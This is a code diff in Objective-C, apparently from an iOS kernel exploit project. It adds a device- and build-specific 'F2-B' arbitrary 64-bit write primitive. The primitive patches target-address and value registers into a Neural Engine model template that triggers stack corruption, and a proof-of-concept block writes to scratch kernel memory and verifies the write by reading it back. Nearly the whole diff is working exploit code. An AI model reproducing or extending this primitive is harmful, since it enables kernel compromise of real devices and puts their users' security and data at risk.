@@ -793,6 +793,37 @@ static BOOL RelayBytesEqual(NSData *left, NSData *right,
         [left isEqualToData:right];
 }
 
+// ═══════════════════════════════════════════════════════════════════════════
+// F2-B constants (iPhone17,2 / 24A446 signed profile)
+// ═══════════════════════════════════════════════════════════════════════════
+#define kF2BTemplateSize       294912
+#define kF2B_W_P_X20_LO       16772
+#define kF2B_W_X20_LO_VALUE   16828
+#define kF2B_W_X20_LO_ZERO    16856
+#define kF2B_W_P_X20_HI       17080
+#define kF2B_W_X20_HI_VALUE   17136
+#define kF2B_W_X20_HI_ZERO    17164
+#define kF2B_W_P_X21_LO       17388
+#define kF2B_W_X21_LO_VALUE   17444
+#define kF2B_W_X21_LO_ZERO    17472
+#define kF2B_W_P_X21_HI       17696
+#define kF2B_W_X21_HI_VALUE   17752
+#define kF2B_W_X21_HI_ZERO    17780
+#define kF2B_W_P_X28_ADD      18004
+#define kF2B_W_X28_ADD_ZERO   18060
+#define kF2B_W_X28_ADD_VALUE  18088
+#define kF2B_W_P_X20_ADD      18312
+#define kF2B_W_X20_ADD_ZERO   18368
+#define kF2B_W_X20_ADD_ZERO2  18396
+#define kF2B_SLOT_X20_LO      365
+#define kF2B_SLOT_X20_HI      366
+#define kF2B_SLOT_X21_LO      363
+#define kF2B_SLOT_X21_HI      364
+#define kF2B_SLOT_X28_ADD     297
+#define kF2B_SLOT_X20_ADD     369
+#define kF2B_WRITE_DELTA28    24
+#define kF2B_WRITE_DELTA20    0
+
 @interface KRWContext () {
     krw_log_block_t _logger;
     NSMutableArray<NSString *> *_transcript;
@@ -800,6 +831,8 @@ static BOOL RelayBytesEqual(NSData *left, NSData *right,
     NSData *_readTemplate;
     NSData *_writeTemplate;
     NSMutableData *_writeModelScratch;
+    NSData *_f2bWriteTemplate;
+    NSMutableData *_f2bWriteModelScratch;
     NSData *_exactWriteTemplate;
     NSData *_zeroTemplate;
     KRWHWXNativeReadLayout _nativeReadLayout;
@@ -1273,6 +1306,29 @@ static void KSLideLogToContext(void *opaque, const char *message) {
                                           sha:@(_profile->exactWriteTemplateSHA256)
                                         error:error];
     if (!_exactWriteTemplate) return NO;
+    {
+        NSURL *f2bURL = [[NSBundle bundleForClass:self.class]
+            URLForResource:@"f2b_write_template" withExtension:@"hwx"];
+        if (!f2bURL) f2bURL = [NSBundle.mainBundle
+            URLForResource:@"f2b_write_template" withExtension:@"hwx"];
+        NSData *f2bRaw = f2bURL ? [NSData dataWithContentsOfURL:f2bURL] : nil;
+        if (f2bRaw && f2bRaw.length == kF2BTemplateSize &&
+            Read32(f2bRaw, 0) == 0xbeefface && Read32(f2bRaw, 4) == 0x80) {
+            uint32_t srcSub = Read32(f2bRaw, 8);
+            if (srcSub != _profile->hwxCPUSubtype) {
+                NSMutableData *rt = [f2bRaw mutableCopy];
+                Write32(rt, 8, _profile->hwxCPUSubtype);
+                f2bRaw = rt;
+            }
+            _f2bWriteTemplate = f2bRaw;
+            _f2bWriteModelScratch = [_f2bWriteTemplate mutableCopy];
+            [self emit:[NSString stringWithFormat:
+                @"F2-B write template loaded (%lu bytes, subtype=%u→%u)",
+                (unsigned long)f2bRaw.length, srcSub, _profile->hwxCPUSubtype]];
+        } else {
+            [self emit:@"F2-B write template not found (non-fatal)"];
+        }
+    }
     _zeroTemplate = [self templateNamed:@(_profile->zeroTemplate)
                                  length:_profile->zeroTemplateSize
                                     sha:@(_profile->zeroTemplateSHA256)
@@ -2615,6 +2671,77 @@ static void KSLideLogToContext(void *opaque, const char *message) {
             h18Completed ? @"loaded" : @"post-store-reject",
             ElapsedMilliseconds(operationStart)]];
     }
+    return YES;
+}
+
+- (BOOL)write64F2BAtAddress:(uint64_t)address
+                       value:(uint64_t)value
+                       error:(NSError **)error {
+    if (!_f2bWriteTemplate || !_f2bWriteModelScratch) {
+        return [self fail:@"F2-B write template not loaded" code:60 error:error];
+    }
+    if (_f2bWriteTemplate.length != kF2BTemplateSize) {
+        return [self fail:@"F2-B write template size mismatch" code:60 error:error];
+    }
+
+    NSMutableData *model = _f2bWriteModelScratch;
+    uint32_t tlo = (uint32_t)address;
+    uint32_t thi = (uint32_t)(address >> 32);
+    uint32_t vlo = (uint32_t)value;
+    uint32_t vhi = (uint32_t)(value >> 32);
+    uint32_t zero = 0;
+    uint32_t delta28 = kF2B_WRITE_DELTA28;
+    uint32_t delta20 = kF2B_WRITE_DELTA20;
+
+    // Patch x20 (target address)
+    uint32_t s_x20_lo = kF2B_SLOT_X20_LO;
+    uint32_t s_x20_hi = kF2B_SLOT_X20_HI;
+    Write32(model, kF2B_W_P_X20_LO,      s_x20_lo);
+    Write32(model, kF2B_W_X20_LO_VALUE,  tlo);
+    Write32(model, kF2B_W_X20_LO_ZERO,   zero);
+    Write32(model, kF2B_W_P_X20_HI,      s_x20_hi);
+    Write32(model, kF2B_W_X20_HI_VALUE,  thi);
+    Write32(model, kF2B_W_X20_HI_ZERO,   zero);
+
+    // Patch x21 (value to write)
+    uint32_t s_x21_lo = kF2B_SLOT_X21_LO;
+    uint32_t s_x21_hi = kF2B_SLOT_X21_HI;
+    Write32(model, kF2B_W_P_X21_LO,      s_x21_lo);
+    Write32(model, kF2B_W_X21_LO_VALUE,  vlo);
+    Write32(model, kF2B_W_X21_LO_ZERO,   zero);
+    Write32(model, kF2B_W_P_X21_HI,      s_x21_hi);
+    Write32(model, kF2B_W_X21_HI_VALUE,  vhi);
+    Write32(model, kF2B_W_X21_HI_ZERO,   zero);
+
+    // Patch x28 additive (delta28 = 24)
+    uint32_t s_x28_add = kF2B_SLOT_X28_ADD;
+    Write32(model, kF2B_W_P_X28_ADD,     s_x28_add);
+    Write32(model, kF2B_W_X28_ADD_ZERO,  zero);
+    Write32(model, kF2B_W_X28_ADD_VALUE, delta28);
+
+    // Patch x20 additive (delta20 = 0)
+    uint32_t s_x20_add = kF2B_SLOT_X20_ADD;
+    Write32(model, kF2B_W_P_X20_ADD,     s_x20_add);
+    Write32(model, kF2B_W_X20_ADD_ZERO,  delta20);
+    Write32(model, kF2B_W_X20_ADD_ZERO2, delta20);
+
+    uint64_t opStart = mach_absolute_time();
+    [self emit:[NSString stringWithFormat:@"F2-B write begin target=%@ value=%@",
+        Hex64(address), Hex64(value)]];
+
+    KRWModelLoadResult *result = [_transport loadModelData:model
+        tag:[NSString stringWithFormat:@"f2b-%016llx-%016llx", address, value]
+        error:error];
+    if (!result) {
+        return [self fail:@"F2-B write transport failure" code:61 error:error];
+    }
+
+    [self emit:[NSString stringWithFormat:
+        @"F2-B write issued target=%@ value=%@ handle=%llu exc=%d elapsed_ms=%llu",
+        Hex64(address), Hex64(value),
+        (unsigned long long)result.programHandle,
+        result.exceptionRaised,
+        ElapsedMilliseconds(opStart)]];
     return YES;
 }
 
@@ -4902,6 +5029,39 @@ static void KSLideLogToContext(void *opaque, const char *message) {
             memset(page, 0, kKernelPageSize);
             uint64_t *marker = (uint64_t *)((uint8_t *)page + 0x300);
             *marker = originalMarker;
+
+            // ═════ F2-B PROOF-OF-CONCEPT: one write to scratch ═════
+            // Verifies the populateBindIO stack-corruption primitive is live
+            // before spending ANE ops on KBULK.  Costs 1 ANE op.
+            if (_f2bWriteTemplate) {
+                uint64_t f2bTestAddr = self.scratchAddress;
+                uint64_t f2bTestVal  = 0xF2B0DEAD0000CAFE;
+                NSError *f2bErr = nil;
+                BOOL f2bOK = [self write64F2BAtAddress:f2bTestAddr
+                                                  value:f2bTestVal
+                                                  error:&f2bErr];
+                [self emit:[NSString stringWithFormat:
+                    @"F2B_PROOF target=%@ value=%@ ok=%d err=%@",
+                    Hex64(f2bTestAddr), Hex64(f2bTestVal),
+                    f2bOK ? 1 : 0,
+                    f2bErr.localizedDescription ?: @"none"]];
+                if (f2bOK) {
+                    uint64_t readback = 0;
+                    NSError *rbErr = nil;
+                    if ([self read64AtAddress:f2bTestAddr value:&readback
+                                        error:&rbErr] && readback == f2bTestVal) {
+                        [self emit:[NSString stringWithFormat:
+                            @"F2B_VERIFIED readback=%@ MATCH", Hex64(readback)]];
+                    } else {
+                        [self emit:[NSString stringWithFormat:
+                            @"F2B_READBACK readback=%@ expected=%@ err=%@",
+                            Hex64(readback), Hex64(f2bTestVal),
+                            rbErr.localizedDescription ?: @"none"]];
+                    }
+                }
+                [_transport checkpointBatchedJournal];
+                [self flushTranscriptDurably];
+            }
 
             // Begin KBULK BEFORE the first kernel read.  This avoids the
             // 22-write64_max overhead of a kread64 call, keeping total ANE
